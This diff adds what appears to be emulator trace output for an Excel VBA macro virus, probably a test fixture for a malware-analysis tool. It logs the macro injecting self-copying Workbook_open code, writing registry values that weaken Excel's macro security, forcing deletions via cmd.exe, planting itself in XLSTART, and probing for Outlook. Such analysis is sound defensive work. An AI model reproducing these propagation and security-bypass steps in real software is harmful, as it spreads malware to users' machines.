@@ -1,0 +1,114 @@
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:2::auto_open , FullEvaluation    , auto_open()
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:3::auto_open , FullEvaluation    , Application.DisplayAlerts = false
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:5::auto_open , FullEvaluation    , Application.ScreenUpdating = false
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:37::delete_this_wk , FullEvaluation    , delete_this_wk()
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:42::delete_this_wk , FullEvaluation    , Set VBProj = Object(ThisWorkbook.VBProject)
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:43::delete_this_wk , PartialEvaluation , Object(ThisWorkbook.VBProject).VBComponents("ThisWorkbook")
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:43::delete_this_wk , PartialEvaluation , Set VBComp = Object(ThisWorkbook.VBProject).VBComponents("ThisWorkbook")
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:44::delete_this_wk , PartialEvaluation , Set CodeMod = Object(ThisWorkbook.VBProject).VBComponents("ThisWorkbook").CodeModule
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:45::delete_this_wk , PartialEvaluation , With Object(ThisWorkbook.VBProject).VBComponents("ThisWorkbook").CodeModule
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:46::delete_this_wk , PartialEvaluation , Object(ThisWorkbook.VBProject).VBComponents("ThisWorkbook").CodeModule.DeleteLines(1, Object(ThisWorkbook.VBProject).VBComponents("ThisWorkbook").CodeModule.CountOfLines)
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:13::copytoworkbook , FullEvaluation    , copytoworkbook()
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:15::copytoworkbook , PartialEvaluation , Object(ThisWorkbook.VBProject).VBComponents("ThisWorkbook")
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:15::copytoworkbook , PartialEvaluation , With Object(ThisWorkbook.VBProject).VBComponents("ThisWorkbook").CodeModule
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:16::copytoworkbook , PartialEvaluation , Object(ThisWorkbook.VBProject).VBComponents("ThisWorkbook").CodeModule.InsertLines(1, "Public WithEvents xx As Application")
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:17::copytoworkbook , PartialEvaluation , Object(ThisWorkbook.VBProject).VBComponents("ThisWorkbook").CodeModule.InsertLines(2, "Private Sub Workbook_open()")
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:18::copytoworkbook , PartialEvaluation , Object(ThisWorkbook.VBProject).VBComponents("ThisWorkbook").CodeModule.InsertLines(3, "Set xx = Application")
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:19::copytoworkbook , PartialEvaluation , Object(ThisWorkbook.VBProject).VBComponents("ThisWorkbook").CodeModule.InsertLines(4, "On Error Resume Next")
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:20::copytoworkbook , PartialEvaluation , Object(ThisWorkbook.VBProject).VBComponents("ThisWorkbook").CodeModule.InsertLines(5, "Application.DisplayAlerts = False")
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:21::copytoworkbook , PartialEvaluation , Object(ThisWorkbook.VBProject).VBComponents("ThisWorkbook").CodeModule.InsertLines(6, "Call do_what")
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:22::copytoworkbook , PartialEvaluation , Object(ThisWorkbook.VBProject).VBComponents("ThisWorkbook").CodeModule.InsertLines(7, "End Sub")
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:23::copytoworkbook , PartialEvaluation , Object(ThisWorkbook.VBProject).VBComponents("ThisWorkbook").CodeModule.InsertLines(8, "Private Sub xx_workbookOpen(ByVal wb As Workbook)")
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:24::copytoworkbook , PartialEvaluation , Object(ThisWorkbook.VBProject).VBComponents("ThisWorkbook").CodeModule.InsertLines(9, "On Error Resume Next")
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:25::copytoworkbook , PartialEvaluation , Object(ThisWorkbook.VBProject).VBComponents("ThisWorkbook").CodeModule.InsertLines(10, "wb.VBProject.References.AddFromGuid _")
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:26::copytoworkbook , PartialEvaluation , Object(ThisWorkbook.VBProject).VBComponents("ThisWorkbook").CodeModule.InsertLines(11, "GUID:=\"{0002E157-0000-0000-C000-000000000046}\", _")
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:27::copytoworkbook , PartialEvaluation , Object(ThisWorkbook.VBProject).VBComponents("ThisWorkbook").CodeModule.InsertLines(12, "Major:=5, Minor:=3")
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:28::copytoworkbook , PartialEvaluation , Object(ThisWorkbook.VBProject).VBComponents("ThisWorkbook").CodeModule.InsertLines(13, "Application.ScreenUpdating = False")
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:29::copytoworkbook , PartialEvaluation , Object(ThisWorkbook.VBProject).VBComponents("ThisWorkbook").CodeModule.InsertLines(14, "Application.DisplayAlerts = False")
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:30::copytoworkbook , PartialEvaluation , Object(ThisWorkbook.VBProject).VBComponents("ThisWorkbook").CodeModule.InsertLines(15, "copystart wb")
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:31::copytoworkbook , PartialEvaluation , Object(ThisWorkbook.VBProject).VBComponents("ThisWorkbook").CodeModule.InsertLines(16, "Application.ScreenUpdating = True")
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:32::copytoworkbook , PartialEvaluation , Object(ThisWorkbook.VBProject).VBComponents("ThisWorkbook").CodeModule.InsertLines(17, "End Sub")
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:8::auto_open , PartialEvaluation , Sheets(...)
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:8::auto_open , UnresolvedValue   , host-data: Sheets(...) has no configured workbook sheet; using symbolic Sheets(...)
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:8::auto_open , PartialEvaluation , IF Sheets(1).Name <> "Macro1" -> Sheets(1).Name <> "Macro1"
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:9::auto_open , PartialEvaluation , Object(ThisWorkbook).Save()
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:10::auto_open , FullEvaluation    , Application.ScreenUpdating = true
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ThisWorkbook.cls:11::Workbook_open , FullEvaluation    , Workbook_open()
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ThisWorkbook.cls:12::Workbook_open , FullEvaluation    , Set xx = Object(Application)
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ThisWorkbook.cls:13::Workbook_open , FullEvaluation    , On Error ResumeNext
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ThisWorkbook.cls:14::Workbook_open , FullEvaluation    , Application.DisplayAlerts = false
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:50::do_what , FullEvaluation    , do_what()
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:696::RestoreAfterOpen , FullEvaluation    , RestoreAfterOpen()
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:698::RestoreAfterOpen , FullEvaluation    , On Error ResumeNext
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:699::RestoreAfterOpen , PartialEvaluation , del_sht = ActiveSheet.Name
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:700::RestoreAfterOpen , FullEvaluation    , Application.ScreenUpdating = false
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:701::RestoreAfterOpen , FullEvaluation    , Application.DisplayAlerts = false
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:702::RestoreAfterOpen , PartialEvaluation , FOR Each sht in Object(ThisWorkbook.Sheets)
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:705::RestoreAfterOpen , PartialEvaluation , Sheets(...)
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:705::RestoreAfterOpen , UnresolvedValue   , host-data: Sheets(...) has no configured workbook sheet; using symbolic Sheets(...)
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:705::RestoreAfterOpen , PartialEvaluation , Sheets(...).Range("A1:F15")
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:705::RestoreAfterOpen , PartialEvaluation , FOR Each rng in Sheets(...).Range("A1:F15")
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:712::RestoreAfterOpen , FullEvaluation    , Application.ScreenUpdating = true
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:198::OpenDoor , FullEvaluation    , OpenDoor()
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:203::OpenDoor , FullEvaluation    , On Error ResumeNext
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:204::OpenDoor , FullEvaluation    , VS = Object(Application.Version)
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:205::OpenDoor , EnvEmulation      , CreateObject("scRiPTinG.fiLEsysTeMoBjEcT")
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:205::OpenDoor , FullEvaluation    , Set Fso = Object(scRiPTinG.fiLEsysTeMoBjEcT)
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:207::OpenDoor , FullEvaluation    , RK1 = "HKEY_CURRENT_USER\\Software\\Microsoft\\Office\\Application.Version\\Excel\\Security\\AccessVBOM"
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:208::OpenDoor , FullEvaluation    , RK2 = "HKEY_CURRENT_USER\\Software\\Microsoft\\Office\\Application.Version\\Excel\\Security\\Level"
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:209::OpenDoor , FullEvaluation    , RK3 = "HKEY_LOCAL_MACHINE\\Software\\Microsoft\\Office\\Application.Version\\Excel\\Security\\AccessVBOM"
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:210::OpenDoor , FullEvaluation    , RK4 = "HKEY_LOCAL_MACHINE\\Software\\Microsoft\\Office\\Application.Version\\Excel\\Security\\Level"
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:212::OpenDoor , FullEvaluation    , KValue1 = 1
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:213::OpenDoor , FullEvaluation    , KValue2 = 1
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:222::WReg , FullEvaluation    , WReg()
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:225::WReg , EnvEmulation      , CreateObject("WScript.Shell")
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:225::WReg , FullEvaluation    , Set oWshell = Object(WScript.Shell)
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:229::WReg , PartialEvaluation , Object(WScript.Shell).RegWrite("HKEY_CURRENT_USER\\Software\\Microsoft\\Office\\Application.Version\\Excel\\Security\\AccessVBOM", 1, "REG_DWORD")
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:231::WReg , FullEvaluation    , Set oWshell = Empty
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:222::WReg , FullEvaluation    , WReg()
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:225::WReg , EnvEmulation      , CreateObject("WScript.Shell")
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:225::WReg , FullEvaluation    , Set oWshell = Object(WScript.Shell)
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:229::WReg , PartialEvaluation , Object(WScript.Shell).RegWrite("HKEY_CURRENT_USER\\Software\\Microsoft\\Office\\Application.Version\\Excel\\Security\\Level", 1, "REG_DWORD")
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:231::WReg , FullEvaluation    , Set oWshell = Empty
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:222::WReg , FullEvaluation    , WReg()
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:225::WReg , EnvEmulation      , CreateObject("WScript.Shell")
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:225::WReg , FullEvaluation    , Set oWshell = Object(WScript.Shell)
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:229::WReg , PartialEvaluation , Object(WScript.Shell).RegWrite("HKEY_LOCAL_MACHINE\\Software\\Microsoft\\Office\\Application.Version\\Excel\\Security\\AccessVBOM", 1, "REG_DWORD")
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:231::WReg , FullEvaluation    , Set oWshell = Empty
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:222::WReg , FullEvaluation    , WReg()
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:225::WReg , EnvEmulation      , CreateObject("WScript.Shell")
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:225::WReg , FullEvaluation    , Set oWshell = Object(WScript.Shell)
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:229::WReg , PartialEvaluation , Object(WScript.Shell).RegWrite("HKEY_LOCAL_MACHINE\\Software\\Microsoft\\Office\\Application.Version\\Excel\\Security\\Level", 1, "REG_DWORD")
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:231::WReg , FullEvaluation    , Set oWshell = Empty
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:177::Microsofthobby , FullEvaluation    , Microsofthobby()
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:181::Microsofthobby , FullEvaluation    , On Error ResumeNext
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:182::Microsofthobby , FullEvaluation    , myfile0 = "C:\\Users\\Public\\Documents\\Book1.xlsm"
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:183::Microsofthobby , FullEvaluation    , MyFile = "C:\\Program Files\\Microsoft Office\\root\\Office16\\XLSTART\\k4.xls"
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:263::WorkbookOpen , FullEvaluation    , WorkbookOpen()
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:264::WorkbookOpen , FullEvaluation    , WorkbookOpen = false
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:265::WorkbookOpen , FullEvaluation    , On Error GoTo { target: "WorkBookNotOpen" }
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:266::WorkbookOpen , PartialEvaluation , Object(Application).Workbooks("k4.xls")
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:266::WorkbookOpen , PartialEvaluation , IF Len(Application.Workbooks(WorkBookName).Name) > 0 -> Len(Application.Workbooks(WorkBookName).Name) > 0
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:270::WorkbookOpen , FullEvaluation    , WorkBookNotOpen:
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:185::Microsofthobby , EnvEmulation      , Environ("comspec") -> "C:\\Windows\\System32\\cmd.exe"
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:185::Microsofthobby , HostAction        , Shell("C:\\Windows\\System32\\cmd.exe /c attrib -S -h \"C:\\Program Files\\Microsoft Office\\root\\Office16\\XLSTART\\K4.XLS\"")
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:186::Microsofthobby , EnvEmulation      , Environ("comspec") -> "C:\\Windows\\System32\\cmd.exe"
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:186::Microsofthobby , HostAction        , Shell("C:\\Windows\\System32\\cmd.exe /c Del /F /Q \"C:\\Program Files\\Microsoft Office\\root\\Office16\\XLSTART\\K4.XLS\"")
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:187::Microsofthobby , EnvEmulation      , Environ("comspec") -> "C:\\Windows\\System32\\cmd.exe"
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:187::Microsofthobby , HostAction        , Shell("C:\\Windows\\System32\\cmd.exe /c RD /S /Q \"C:\\Program Files\\Microsoft Office\\root\\Office16\\XLSTART\\K4.XLS\"")
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:190::Microsofthobby , FullEvaluation    , Application.ScreenUpdating = false
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:191::Microsofthobby , FullEvaluation    , ThisWorkbook.IsAddin = true
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:192::Microsofthobby , PartialEvaluation , Object(ThisWorkbook).SaveCopyAs("C:\\Program Files\\Microsoft Office\\root\\Office16\\XLSTART\\k4.xls")
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:193::Microsofthobby , FullEvaluation    , ThisWorkbook.IsAddin = false
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:194::Microsofthobby , FullEvaluation    , Application.ScreenUpdating = true
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:273::ActionJudge , FullEvaluation    , ActionJudge()
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:280::ActionJudge , EnvEmulation      , CreateObject("WScript.Shell")
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:280::ActionJudge , FullEvaluation    , Set WshShell = Object(WScript.Shell)
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:281::ActionJudge , PartialEvaluation , Object(WScript.Shell).RegRead("HKEY_CLASSES_ROOT\\mailto\\shell\\open\\command\\")
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:281::ActionJudge , PartialEvaluation , IF Not InStr(UCase(WshShell.RegRead("HKEY_CLASSES_ROOT\mailto\shell\open\command\")), "OUTLOOK.EXE") > 0 -> Not InStr(UCase(WshShell.RegRead("HKEY_CLASSES_ROOT\mailto\shell\open\command\")), "OUTLOOK.EXE") > 0
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:598::if_outlook_open , FullEvaluation    , if_outlook_open()
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:599::if_outlook_open , EnvEmulation      , GetObject("WinMgmts:")
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:599::if_outlook_open , PartialEvaluation , Object(WinMgmts:).InstancesOf("Win32_Process")
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:599::if_outlook_open , PartialEvaluation , Set objs = Object(WinMgmts:).InstancesOf("Win32_Process")
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:600::if_outlook_open , FullEvaluation    , if_outlook_open = false
+VBA:254a6bb528a75351ff897f626f95aa1f2e10427c586422525622fe2406e4da61/ToDOLE.bas:601::if_outlook_open , PartialEvaluation , FOR Each obj in Object(WinMgmts:).InstancesOf("Win32_Process")
